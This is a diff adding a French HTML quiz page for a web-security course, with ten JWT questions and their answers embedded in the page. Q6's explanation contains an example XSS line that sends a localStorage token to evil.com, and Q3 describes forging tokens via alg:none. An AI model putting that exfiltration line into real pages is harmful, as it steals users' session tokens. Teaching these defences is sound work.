@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="referrer" content="no-referrer">
+  <meta http-equiv="X-Content-Type-Options" content="nosniff">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com https://cdn.tailwindcss.com https://cdn.jsdelivr.net https://unpkg.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com https://cdnjs.cloudflare.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; font-src 'self' https://fonts.gstatic.com https://fonts.googleapis.com; connect-src 'self' http://localhost:4000 https://api.alaaelhussein.fr; object-src 'none'; base-uri 'self';">
+  <title>A03 — Exercices JWT | Authentification sécurisée</title>
+  <link rel="stylesheet" href="../shared.css">
+  <style>:root{--auth:#f97316;--auth-dark:#c2410c;}</style>
+</head>
+<body>
+<header class="site-header">
+  <span class="header-title">🔐 Auth sécurisée</span>
+  <span class="header-sub">A03 — Exercices JWT & Tokens</span>
+  <a class="back-link" href="../auth/index.html">← Modules</a>
+</header>
+<div class="layout">
+  <nav class="sidebar">
+    <div class="sidebar-title">A03 — Exercices</div>
+    <a href="#q1" class="nav-link">Q1 — Structure JWT</a>
+    <a href="#q2" class="nav-link">Q2 — Payload lisible</a>
+    <a href="#q3" class="nav-link">Q3 — alg:none</a>
+    <a href="#q4" class="nav-link">Q4 — Claim exp</a>
+    <a href="#q5" class="nav-link">Q5 — HS256 vs RS256</a>
+    <a href="#q6" class="nav-link">Q6 — localStorage</a>
+    <a href="#q7" class="nav-link">Q7 — Refresh token</a>
+    <a href="#q8" class="nav-link">Q8 — Claim jti</a>
+    <a href="#q9" class="nav-link">Q9 — Durée access token</a>
+    <a href="#q10" class="nav-link">Q10 — Cookie HttpOnly</a>
+    <a href="cours.html" class="nav-link" style="margin-top:1rem;color:var(--auth)">← Cours</a>
+  </nav>
+  <main class="content">
+    <section class="section">
+      <h1 style="font-size:1.2rem;margin-bottom:0.2rem">Exercices — A03 JWT & Tokens</h1>
+      <p style="color:var(--muted);font-size:0.83rem;margin-bottom:1.5rem">10 questions sur la structure, la sécurité et les bonnes pratiques JWT.</p>
+
+      <div class="exo-card" id="q1">
+        <div class="exo-num">Q1</div>
+        <div class="exo-question">Un JWT est composé de 3 parties séparées par des points. Quel est leur ordre correct ?</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q1" value="0"> Payload.Header.Signature</label>
+          <label class="qcm-opt"><input type="radio" name="q1" value="1"> Header.Payload.Signature</label>
+          <label class="qcm-opt"><input type="radio" name="q1" value="2"> Signature.Header.Payload</label>
+          <label class="qcm-opt"><input type="radio" name="q1" value="3"> Header.Signature.Payload</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q1',1,'Un JWT suit le format Header.Payload.Signature. Le Header contient l\'algorithme et le type. Le Payload contient les claims (sub, exp, rôle...). La Signature est calculée sur Header+Payload et permet de vérifier l\'intégrité sans nécessiter de lookup serveur.')">Vérifier</button>
+        <div class="feedback" id="q1-fb"></div>
+      </div>
+
+      <div class="exo-card" id="q2">
+        <div class="exo-num">Q2</div>
+        <div class="exo-question">Le payload d'un JWT est encodé en Base64URL. Que peut faire un utilisateur avec cette donnée ?</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q2" value="0"> Rien — le payload est chiffré et illisible</label>
+          <label class="qcm-opt"><input type="radio" name="q2" value="1"> Le lire facilement avec atob() ou jwt.io — mais pas le modifier sans invalider la signature</label>
+          <label class="qcm-opt"><input type="radio" name="q2" value="2"> Le modifier librement pour changer son rôle</label>
+          <label class="qcm-opt"><input type="radio" name="q2" value="3"> Le déchiffrer uniquement avec la clé publique</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q2',1,'Base64URL est un ENCODAGE, pas un CHIFFREMENT. N\'importe qui peut décoder le payload avec atob() en JS ou sur jwt.io. MAIS toute modification invalide la signature — le serveur rejettera le token modifié. Conclusion : ne jamais mettre de données sensibles (mot de passe, carte bancaire) dans un JWT.')">Vérifier</button>
+        <div class="feedback" id="q2-fb"></div>
+      </div>
+
+      <div class="exo-card" id="q3">
+        <div class="exo-num">Q3</div>
+        <div class="exo-question">Qu'est-ce que la vulnérabilité <code>alg:none</code> dans les JWT ?</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q3" value="0"> Un JWT sans date d'expiration</label>
+          <label class="qcm-opt"><input type="radio" name="q3" value="1"> Une bibliothèque qui accepte des tokens dont la signature est omise si alg="none" est dans le header</label>
+          <label class="qcm-opt"><input type="radio" name="q3" value="2"> L'utilisation de l'algorithme None pour chiffrer le payload</label>
+          <label class="qcm-opt"><input type="radio" name="q3" value="3"> Un token sans identifiant jti</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q3',1,'alg:none est une faille dans certaines bibliothèques JWT : si le header indique alg=&quot;none&quot;, elles n\'exigent pas de signature. Un attaquant peut créer un token arbitraire (role=admin, exp=∞) sans connaître le secret. Parade : spécifier une whitelist d\'algorithmes : jwt.verify(token, secret, { algorithms: [\'HS256\'] }).')">Vérifier</button>
+        <div class="feedback" id="q3-fb"></div>
+      </div>
+
+      <div class="exo-card" id="q4">
+        <div class="exo-num">Q4</div>
+        <div class="exo-question">Que se passe-t-il si un JWT ne contient pas de claim <code>exp</code> ?</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q4" value="0"> Le token expire après 24h par défaut</label>
+          <label class="qcm-opt"><input type="radio" name="q4" value="1"> Le token n'expire jamais — valide indéfiniment jusqu'à rotation de la clé</label>
+          <label class="qcm-opt"><input type="radio" name="q4" value="2"> Le token est automatiquement rejeté par les bibliothèques</label>
+          <label class="qcm-opt"><input type="radio" name="q4" value="3"> Le token expire au logout de l'utilisateur</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q4',1,'Sans claim exp, un JWT est valide indéfiniment. Si ce token est volé, l\'attaquant peut l\'utiliser pour toujours (jusqu\'à ce que le secret change). Bonne pratique : TOUJOURS inclure exp avec une courte durée (15 min pour les access tokens). expiresIn: \'15m\' dans jsonwebtoken.')">Vérifier</button>
+        <div class="feedback" id="q4-fb"></div>
+      </div>
+
+      <div class="exo-card" id="q5">
+        <div class="exo-num">Q5</div>
+        <div class="exo-question">Quel est l'avantage de RS256 par rapport à HS256 dans une architecture multi-services ?</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q5" value="0"> RS256 est plus rapide à calculer</label>
+          <label class="qcm-opt"><input type="radio" name="q5" value="1"> Les services peuvent vérifier les tokens avec la clé publique sans avoir accès au secret de signature</label>
+          <label class="qcm-opt"><input type="radio" name="q5" value="2"> RS256 ne nécessite pas d'algorithme de hachage</label>
+          <label class="qcm-opt"><input type="radio" name="q5" value="3"> RS256 chiffre le payload contrairement à HS256</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q5',1,'Avec HS256 (symétrique), tous les services qui vérifient les tokens doivent partager le même secret — si un service est compromis, tous les tokens sont en danger. RS256 (asymétrique) : seul l\'auth service possède la clé privée. Les autres services ont juste la clé publique pour vérifier — le principe du moindre privilège.')">Vérifier</button>
+        <div class="feedback" id="q5-fb"></div>
+      </div>
+
+      <div class="exo-card" id="q6">
+        <div class="exo-num">Q6</div>
+        <div class="exo-question">Pourquoi stocker un JWT dans <code>localStorage</code> est dangereux ?</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q6" value="0"> localStorage est trop lent pour des tokens JWT</label>
+          <label class="qcm-opt"><input type="radio" name="q6" value="1"> localStorage est accessible à tout JavaScript — un XSS peut exfiltrer le token</label>
+          <label class="qcm-opt"><input type="radio" name="q6" value="2"> localStorage expire après 30 minutes</label>
+          <label class="qcm-opt"><input type="radio" name="q6" value="3"> Les navigateurs bloquent l'accès à localStorage pour les tokens</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q6',1,'localStorage.getItem(\'jwt\') est lisible par tout script JS de la page. Une XSS — même minime — peut envoyer le token à un serveur attaquant : fetch(\"https://evil.com/\"+localStorage.getItem(\"jwt\")). Solution recommandée : stocker le JWT dans un cookie HttpOnly+Secure+SameSite=Strict — JavaScript ne peut pas y accéder.')">Vérifier</button>
+        <div class="feedback" id="q6-fb"></div>
+      </div>
+
+      <div class="exo-card" id="q7">
+        <div class="exo-num">Q7</div>
+        <div class="exo-question">Qu'est-ce que la rotation du refresh token et pourquoi est-elle importante ?</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q7" value="0"> Renouveler le refresh token toutes les 24h automatiquement</label>
+          <label class="qcm-opt"><input type="radio" name="q7" value="1"> Remplacer le refresh token à chaque utilisation — un refresh token volé devient détectable</label>
+          <label class="qcm-opt"><input type="radio" name="q7" value="2"> Changer le secret de signature régulièrement</label>
+          <label class="qcm-opt"><input type="radio" name="q7" value="3"> Avoir plusieurs refresh tokens valides simultanément</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q7',1,'La rotation : à chaque utilisation d\'un refresh token, on en génère un nouveau et on invalide l\'ancien. Si un attaquant vole le refresh token et tente de l\'utiliser après l\'utilisateur légitime → l\'ancien token est déjà invalidé → détection de replay attack → on peut révoquer toute la famille de tokens.')">Vérifier</button>
+        <div class="feedback" id="q7-fb"></div>
+      </div>
+
+      <div class="exo-card" id="q8">
+        <div class="exo-num">Q8</div>
+        <div class="exo-question">À quoi sert le claim <code>jti</code> (JWT ID) ?</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q8" value="0"> Identifier le type d'algorithme utilisé</label>
+          <label class="qcm-opt"><input type="radio" name="q8" value="1"> Identifier l'utilisateur propriétaire du token</label>
+          <label class="qcm-opt"><input type="radio" name="q8" value="2"> Identifier de façon unique le token — permet de le blacklister individuellement</label>
+          <label class="qcm-opt"><input type="radio" name="q8" value="3"> Indiquer la date de création du token</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q8',2,'jti (JWT ID) est un UUID unique par token. Il permet de stocker ce jti en blacklist Redis lors du logout : await redis.setex(\"blacklist:\"+jti, ttl, \"1\"). Avant d\'accepter un token, on vérifie que son jti n\'est pas en blacklist. Solution pour la révocation immédiate sans base de données de sessions.')">Vérifier</button>
+        <div class="feedback" id="q8-fb"></div>
+      </div>
+
+      <div class="exo-card" id="q9">
+        <div class="exo-num">Q9</div>
+        <div class="exo-question">Quelle est la durée recommandée pour un access token JWT en production ?</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q9" value="0"> 24 heures</label>
+          <label class="qcm-opt"><input type="radio" name="q9" value="1"> 7 jours</label>
+          <label class="qcm-opt"><input type="radio" name="q9" value="2"> 5-15 minutes</label>
+          <label class="qcm-opt"><input type="radio" name="q9" value="3"> 1 heure</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q9',2,'Les access tokens doivent être courts (5-15 min) pour limiter la fenêtre d\'exploitation en cas de vol. Un token volé de 5 minutes est beaucoup moins dangereux qu\'un token de 24h. Le refresh token (7-30 jours, stocké HttpOnly) gère le renouvellement automatique transparent pour l\'utilisateur.')">Vérifier</button>
+        <div class="feedback" id="q9-fb"></div>
+      </div>
+
+      <div class="exo-card" id="q10">
+        <div class="exo-num">Q10</div>
+        <div class="exo-question">Stocker un JWT dans un cookie HttpOnly+Secure+SameSite=Strict protège contre :</div>
+        <div class="qcm-opts">
+          <label class="qcm-opt"><input type="radio" name="q10" value="0"> Les attaques de brute force sur le secret JWT</label>
+          <label class="qcm-opt"><input type="radio" name="q10" value="1"> XSS (vol de token par JS) ET CSRF (requêtes cross-site forçant l'auth)</label>
+          <label class="qcm-opt"><input type="radio" name="q10" value="2"> Uniquement le XSS — le CSRF reste possible</label>
+          <label class="qcm-opt"><input type="radio" name="q10" value="3"> Uniquement le CSRF — le XSS peut toujours voler le token</label>
+        </div>
+        <button class="btn btn-sm" style="background:var(--auth);border:none;color:#fff" onclick="checkQCM('q10',1,'HttpOnly protège contre XSS : JS ne peut pas lire le cookie. SameSite=Strict protège contre CSRF : le cookie n\'est pas envoyé dans les requêtes cross-site. Secure assure la transmission uniquement HTTPS. C\'est la combinaison recommandée pour stocker des tokens d\'authentification.')">Vérifier</button>
+        <div class="feedback" id="q10-fb"></div>
+      </div>
+
+    </section>
+  </main>
+</div>
+<footer class="site-footer">Formation Sécurité Web · A03 — Exercices JWT</footer>
+<script src="exercices.js"></script>
+<script src="../shared.js" defer></script>
+</body>
+</html>
